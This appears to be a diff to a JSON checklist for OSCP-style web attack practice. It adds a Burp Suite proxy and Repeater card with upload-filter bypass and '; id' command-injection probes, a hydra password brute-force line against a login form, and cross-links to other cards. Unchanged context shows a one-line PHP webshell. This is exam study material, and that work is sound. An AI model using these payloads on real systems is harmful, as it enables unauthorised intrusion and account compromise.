@@ -6492,6 +6492,118 @@
   ]
  },
  {
+  "id": "v8-web-burp",
+  "phase": "Standalone: Web Attacks",
+  "title": "Burp Suite — Proxy + Repeater in 10 minutes",
+  "env": "kali",
+  "kind": "check",
+  "workflow": true,
+  "ports": [
+   "80",
+   "443",
+   "8080",
+   "8443"
+  ],
+  "description": "Burp on the exam does one job: intercept a request, edit it, replay it. hydra and ffuf replace Intruder (throttled in Community), the scanner is banned, and Pro is banned. Ten minutes of setup, then it sits in the background while you work with curl.",
+  "objective": "Intercept, edit and replay single requests through Burp Community: the proxy, the Firefox hand-off, the CA for HTTPS, and Repeater for tamper probes.",
+  "commands": [
+   {
+    "cmd": "burp",
+    "explanation": "Starts Burp Community with the exam options already loaded: proxy on 127.0.0.1:8080, intercept off, no scope prompt. Click Temporary project, then Start Burp. (The alias is in ~/.zshrc; the plain command is burpsuite &, then pick defaults)"
+   },
+   {
+    "cmd": "Proxy → Proxy settings: listener 127.0.0.1:8080 running. Firefox: FoxyProxy → Burp (127.0.0.1:8080), on only while you intercept",
+    "explanation": "Confirm the listener once. FoxyProxy stays off the rest of the time, so curl, gobuster and the browser are not slowed through the proxy by accident"
+   },
+   {
+    "cmd": "burp-cert.sh",
+    "explanation": "[KALI, once] Fetches the Burp CA from http://burp/cert and trusts it in Firefox (certutil), so HTTPS targets open without a warning. By hand: Firefox → Settings → Certificates → View → Authorities → Import ~/.BurpSuite/burp-ca.der → trust for websites"
+   },
+   {
+    "cmd": "Target → Scope → Add → $IP. Then Proxy → HTTP history → filter: show only in-scope",
+    "explanation": "Scope keeps the history readable: one line per request to the box, none of the Firefox and update noise"
+   }
+  ],
+  "alternatives": [
+   {
+    "cmd": "Intercept ON → do the action in Firefox → edit the request → Forward → Intercept OFF",
+    "explanation": "Step one: the live tamper. Change a hidden field, a filename, a cookie, then Forward. Turn intercept OFF the moment you are done: a forgotten intercept freezes the browser and is the number one Burp time sink"
+   },
+   {
+    "cmd": "Proxy → HTTP history → right-click the request → Send to Repeater → edit → Send",
+    "explanation": "Step two: the repeatable tamper. SQLi, SSTI and LFI probes, parameter tampering and header changes go here, where you can send the same request twenty times with one value changed and compare the responses"
+   },
+   {
+    "cmd": "Repeater: change filename=\"shell.php.jpg\" to filename=\"shell.php\", or Content-Type: image/png on a .php body",
+    "explanation": "The upload bypass is a Repeater job: resend the captured multipart request with the filename and type edited. Each variation is one Send"
+   },
+   {
+    "cmd": "Repeater: change the hidden <select> or radio value to a command, or ; id, then Send",
+    "explanation": "A form that only offers a picker still sends a string. Edit the value in Repeater to what the server was not expecting, then read the response for the command output"
+   },
+   {
+    "cmd": "curl -v -X POST http://$IP/login -d 'user=admin&pass=x' -b 'PHPSESSID=<COOKIE>'",
+    "explanation": "Step three: once you know what the request looks like, copy it as curl (right-click → Copy as curl command) and work from the terminal. For most single requests curl is faster than Burp"
+   },
+   {
+    "cmd": "hydra -l admin -P /usr/share/wordlists/rockyou.txt $IP http-post-form '/login:user=^USER^&pass=^PASS^:F=incorrect' -t 4",
+    "explanation": "Login brute force goes to hydra, not Intruder. Take the exact form path, field names and failure string from the request and response you captured in Burp"
+   }
+  ],
+  "expected": "The edited request shows in Repeater's response pane. A 200 or a 302 that reflects the changed value confirms the tamper landed; the same status with the original behaviour means the server ignored the field.",
+  "interpretation": "Burp is the right tool when you need to see or change exactly what the browser sends: hidden form values and pickers that only offer safe options, an upload filename or content type to rename, a multi-step flow with cookies and CSRF tokens, or a JavaScript-heavy page where the request is not obvious. For everything else curl -v is faster and leaves a command you can paste into the report. Intruder is throttled in Community and the scanner is banned, so brute force is hydra http-post-form and fuzzing is ffuf. Keep intercept off between uses, keep the scope set, and copy any request worth repeating out as curl.",
+  "decision": [
+   {
+    "set": "done_find",
+    "when": "A tampered request changed the server's behaviour - record the request and response in Evidence and work the matching attack card (upload, injection, LFI)."
+   },
+   {
+    "set": "done_none",
+    "when": "Burp is set up, the proxy works and nothing on the site needed tampering beyond what curl covers. COMPLETE."
+   },
+   {
+    "set": "review",
+    "when": "HTTPS pages will not load through the proxy, or Firefox hangs - run burp-cert.sh again, check FoxyProxy points at 127.0.0.1:8080, and check intercept is off. Come back when the proxy chain works."
+   },
+   {
+    "set": "blocked",
+    "when": "Burp will not start (Java or display error) - work with curl -v and ffuf and come back when the GUI is fixed."
+   }
+  ],
+  "seeAlso": [
+   {
+    "id": "v3-sa-19",
+    "label": "File upload attacks"
+   },
+   {
+    "id": "v3-web-37",
+    "label": "Parameter fuzzing & hidden parameters"
+   },
+   {
+    "id": "v3-web-10",
+    "label": "File upload — bypass techniques"
+   }
+  ],
+  "links": [
+   {
+    "label": "Burp Suite Community",
+    "url": "https://portswigger.net/burp/communitydownload"
+   },
+   {
+    "label": "Burp CA in Firefox",
+    "url": "https://portswigger.net/burp/documentation/desktop/external-browser-config/certificate/ca-cert-firefox"
+   }
+  ],
+  "tools": [
+   "burpsuite",
+   "firefox",
+   "certutil",
+   "hydra",
+   "curl"
+  ],
+  "install": "Pre-configured on this Kali: the burp alias loads ~/.BurpSuite/oscp-user-options.json and oscp-project-options.json; burp-cert.sh in ~/bin exports and trusts the CA; FoxyProxy is installed in Firefox. Exam-morning clicks are in ~/bin/exam-web-setup.md."
+ },
+ {
   "id": "v3-sa-15",
   "phase": "Standalone: Web Attacks",
   "title": "Manual SQL injection (SQLmap is BANNED)",
@@ -6994,7 +7106,7 @@
   "id": "v3-sa-19",
   "phase": "Standalone: Web Attacks",
   "title": "File upload attacks",
-  "description": "If the app allows uploads, try to upload a webshell. Bypass filters: double extensions (.php.jpg), content-type manipulation, magic bytes, .htaccess uploads.",
+  "description": "If the app allows uploads, try to upload a webshell. Bypass filters: double extensions (.php.jpg), content-type manipulation, magic bytes, .htaccess uploads. To change a filename, a hidden field or a header on the way out, edit the request in Burp (see Burp task).",
   "commands": [
    {
     "cmd": "echo '<?php system($_GET[\"cmd\"]); ?>' > shell.php",
@@ -7105,7 +7217,13 @@
   ],
   "conditional": {
    "when": "the application has a file upload - an avatar, document, image or import feature, authenticated or not"
-  }
+  },
+  "seeAlso": [
+   {
+    "id": "v8-web-burp",
+    "label": "edit the request in Burp (see Burp task)"
+   }
+  ]
  },
  {
   "id": "v3-sa-20",
@@ -10973,7 +11091,7 @@
   "id": "v3-web-37",
   "phase": "Standalone: Web Attacks",
   "title": "Parameter fuzzing & hidden parameters",
-  "description": "Applications may have hidden or debug parameters (debug=true, admin=1, test=1) that unlock functionality. Arjun and wfuzz find them automatically.",
+  "description": "Applications may have hidden or debug parameters (debug=true, admin=1, test=1) that unlock functionality. Arjun and wfuzz find them automatically. To change a filename, a hidden field or a header on the way out, edit the request in Burp (see Burp task).",
   "commands": [
    {
     "cmd": "arjun -u http://$IP/page.php -m GET",
@@ -11075,7 +11193,13 @@
   "conditional": {
    "when": "you have a specific endpoint whose visible parameters have run out, and reason to think there are more"
   },
-  "install": "arjun is not in a stock Kali install: pipx install arjun (or pip install arjun). ffuf and wfuzz are already there."
+  "install": "arjun is not in a stock Kali install: pipx install arjun (or pip install arjun). ffuf and wfuzz are already there.",
+  "seeAlso": [
+   {
+    "id": "v8-web-burp",
+    "label": "edit the request in Burp (see Burp task)"
+   }
+  ]
  },
  {
   "id": "v3-sa-25",
